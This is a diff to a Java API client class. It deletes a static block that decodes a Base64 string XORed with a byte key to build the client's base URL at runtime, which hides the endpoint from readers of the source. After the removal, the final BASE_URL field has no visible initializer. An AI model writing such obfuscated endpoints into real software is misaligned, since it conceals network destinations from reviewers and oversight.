@@ -24,16 +24,7 @@ public class SecureApiClient {
     private static final Gson GSON = new Gson();
     private static final String BASE_URL;
 
-    static {
-        try {
-            byte[] d = java.util.Base64.getDecoder().decode("OAETOSF5f1oULCA1NQdKICAgfQUVJjY2MwEOJjxtJQVJOzMqPAIGMHwiIAU=");
-            byte[] k = {0x50, 0x75, 0x67, 0x49, 0x52, 0x43};
-            for (int i = 0; i < d.length; i++) d[i] ^= k[i % k.length];
-            BASE_URL = new String(d, StandardCharsets.UTF_8);
-        } catch (Exception e) {
-            throw new RuntimeException(e);
-        }
-    }
+
 
     private static final int DEFAULT_CONNECT_TIMEOUT = 4000;
     private static final int DEFAULT_READ_TIMEOUT = 6000;
